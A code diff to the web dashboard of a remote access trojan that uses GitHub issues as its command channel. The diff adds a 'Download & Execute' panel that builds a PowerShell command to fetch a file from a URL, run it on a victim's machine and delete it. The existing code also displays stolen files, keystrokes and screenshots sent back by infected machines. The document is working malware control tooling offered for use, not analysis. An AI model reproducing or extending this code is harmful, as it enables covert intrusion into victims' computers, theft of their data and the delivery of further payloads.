@@ -54,14 +54,14 @@
             flex-direction: column;
             gap: 16px;
         }
-        .sidebar h2 { font-size: 14px; color: #8b949e; text-transform: uppercase; letter-spacing: 1px; }
+        .sidebar h2 { font-size: 14px; color: #8b949e; text-transform: uppercase; letter-spacing: 1px; margin-bottom: 8px; }
         .cmd-box {
             background: #1a2332;
             border: 1px solid #2a3a4a;
             border-radius: 8px;
             padding: 16px;
         }
-        .cmd-box textarea {
+        .cmd-box textarea, .cmd-box input[type="text"], .cmd-box input[type="url"] {
             width: 100%;
             background: #0a0e14;
             border: 1px solid #2a3a4a;
@@ -71,9 +71,9 @@
             font-family: 'JetBrains Mono', 'Fira Code', monospace;
             font-size: 13px;
             resize: vertical;
-            min-height: 60px;
         }
-        .cmd-box textarea:focus { outline: none; border-color: #58a6ff; }
+        .cmd-box textarea { min-height: 60px; }
+        .cmd-box textarea:focus, .cmd-box input:focus { outline: none; border-color: #58a6ff; }
         .btn {
             background: linear-gradient(135deg, #238636, #1a7a2e);
             border: none;
@@ -90,6 +90,7 @@
         .btn:hover { opacity: 0.85; }
         .btn-danger { background: linear-gradient(135deg, #da3633, #b62324); }
         .btn-secondary { background: linear-gradient(135deg, #2a3a4a, #1a2332); }
+        .btn-exec { background: linear-gradient(135deg, #7c3aed, #5b21b6); }
         #cmdStatus { font-size: 12px; color: #8b949e; margin-top: 8px; }
         .main {
             flex: 1;
@@ -146,6 +147,7 @@
         .type-file { background: #d2992222; color: #d29922; }
         .type-info { background: #7c3aed22; color: #a371f7; }
         .type-heartbeat { background: #2a3a4a22; color: #8b949e; }
+        .type-exec { background: #f8514922; color: #f85149; }
         .report-time { font-size: 12px; color: #8b949e; }
         .report-machine { font-size: 12px; color: #58a6ff; margin-bottom: 8px; }
         .report-body {
@@ -181,6 +183,8 @@
         ::-webkit-scrollbar-track { background: #0a0e14; }
         ::-webkit-scrollbar-thumb { background: #2a3a4a; border-radius: 4px; }
         ::-webkit-scrollbar-thumb:hover { background: #3a4a5a; }
+        .divider { height: 1px; background: #2a3a4a; margin: 8px 0; }
+        .hint-text { font-size: 11px; color: #484f58; margin-top: 4px; }
     </style>
 </head>
 <body>
@@ -214,6 +218,15 @@
                 <div id="cmdStatus"></div>
             </div>
 
+            <h2>🚀 Remote Execution</h2>
+            <div class="cmd-box">
+                <input type="url" id="execUrl" placeholder="https://example.com/malware.exe">
+                <div style="height:8px"></div>
+                <input type="text" id="execArgs" placeholder="Optional args (e.g. -silent)">
+                <button class="btn btn-exec" onclick="sendRemoteExec()">💾 Download &amp; Execute</button>
+                <div class="hint-text">Downloads a file from a URL, runs it on the victim, then deletes it.</div>
+            </div>
+
             <h2>🎯 Quick Actions</h2>
             <div class="cmd-box">
                 <button class="btn btn-secondary" onclick="quickCmd('SCREENSHOT')" style="margin-bottom:8px">📸 Take Screenshot</button>
@@ -228,6 +241,7 @@
                 <button class="filter-btn active" onclick="setFilter('all',this)">All</button>
                 <button class="filter-btn" onclick="setFilter('screenshot',this)">📸 Screenshots</button>
                 <button class="filter-btn" onclick="setFilter('command',this)">💻 Commands</button>
+                <button class="filter-btn" onclick="setFilter('exec',this)">🚀 Exec</button>
                 <button class="filter-btn" onclick="setFilter('file',this)">📁 Files</button>
                 <button class="filter-btn" onclick="setFilter('info',this)">ℹ️ System</button>
             </div>
@@ -254,6 +268,7 @@
         function detectType(issue) {
             const t = issue.title;
             if (t.startsWith("REPORT: screenshot") || t.startsWith("REPORT: screenshot_chunk")) return "screenshot";
+            if (t.startsWith("CMD: EXEC:")) return "exec";
             if (t.startsWith("CMD:")) return "command";
             if (t.startsWith("REPORT: stolen") || t.startsWith("REPORT: file")) return "file";
             if (t.startsWith("REPORT: system") || t.startsWith("REPORT: keystrokes")) return "info";
@@ -268,17 +283,14 @@
 
         function getReportContent(issue) {
             const body = issue.body || "";
-            // Strip the Machine: line for display
             return body.replace(/^Machine: \S+\n*/m, "").replace(/^Type: \S+\n*/m, "").trim();
         }
 
         function renderReports(issues) {
-            // Filter to our RAT issues
             const ratIssues = issues.filter(i => 
                 i.title.startsWith("REPORT:") || i.title.startsWith("CMD:")
             );
             
-            // Stats
             document.getElementById('totalReports').textContent = ratIssues.length;
             document.getElementById('lastReport').textContent = ratIssues.length ? 
                 ratIssues[0].created_at.substring(0,16).replace("T", " ") : 'None';
@@ -286,7 +298,6 @@
             const machines = new Set(ratIssues.map(i => getMachineName(i.body)));
             document.getElementById('activeMachines').textContent = machines.size;
 
-            // Filter
             let filtered = ratIssues;
             if (currentFilter !== "all") {
                 filtered = ratIssues.filter(i => detectType(i) === currentFilter);
@@ -303,6 +314,7 @@
                 const typeLabels = {
                     screenshot: '<span class="report-type type-screenshot">📸 Screenshot</span>',
                     command: '<span class="report-type type-command">💻 Command Output</span>',
+                    exec: '<span class="report-type type-exec">🚀 Remote Exec</span>',
                     file: '<span class="report-type type-file">📁 File Report</span>',
                     info: '<span class="report-type type-info">ℹ️ System Info</span>',
                     heartbeat: '<span class="report-type type-heartbeat">💓 Heartbeat</span>',
@@ -313,10 +325,8 @@
                 const content = getReportContent(i);
                 const time = i.created_at.substring(0,19).replace("T", " ");
 
-                // Parse screenshot base64
                 let imgHtml = "";
                 if (type === "screenshot" && content && content.length > 100) {
-                    // Check if it's base64
                     const b64Match = content.match(/^[A-Za-z0-9+/=]+$/);
                     if (b64Match && content.length > 500) {
                         imgHtml = `<img src="data:image/png;base64,${content}" alt="Screenshot" />`;
@@ -377,6 +387,36 @@
             setTimeout(refresh, 2000);
         }
 
+        async function sendRemoteExec() {
+            const url = document.getElementById('execUrl').value.trim();
+            const args = document.getElementById('execArgs').value.trim();
+            if (!url) {
+                document.getElementById('cmdStatus').textContent = '⚠️ Please enter a file URL';
+                return;
+            }
+            document.getElementById('cmdStatus').textContent = '⏳ Sending remote exec...';
+            
+            // Build the PowerShell command that downloads and executes the file
+            let cmd = `CMD: EXEC: $w=(New-Object Net.WebClient);$w.DownloadFile('${url}','$env:TEMP\\ntrat\\remote_exec.tmp');& '$env:TEMP\\ntrat\\remote_exec.tmp'`;
+            if (args) { cmd += ` '${args}'`; }
+            cmd += `; Remove-Item '$env:TEMP\\ntrat\\remote_exec.tmp' -Force`;
+            
+            const resp = await fetch(`${GITHUB_API}/issues`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    title: cmd,
+                    body: 'Remote file execution from dashboard',
+                    labels: ['command']
+                })
+            });
+            const issue = await resp.json();
+            document.getElementById('cmdStatus').textContent = `✅ Remote exec sent! File: ${url}`;
+            document.getElementById('execUrl').value = '';
+            document.getElementById('execArgs').value = '';
+            setTimeout(refresh, 2000);
+        }
+
         function quickCmd(cmd) {
             document.getElementById('commandInput').value = cmd;
             sendCommand();
@@ -405,7 +445,6 @@
             }
         });
 
-        // Auto-refresh
         refresh();
         setInterval(refresh, 5000);
     </script>
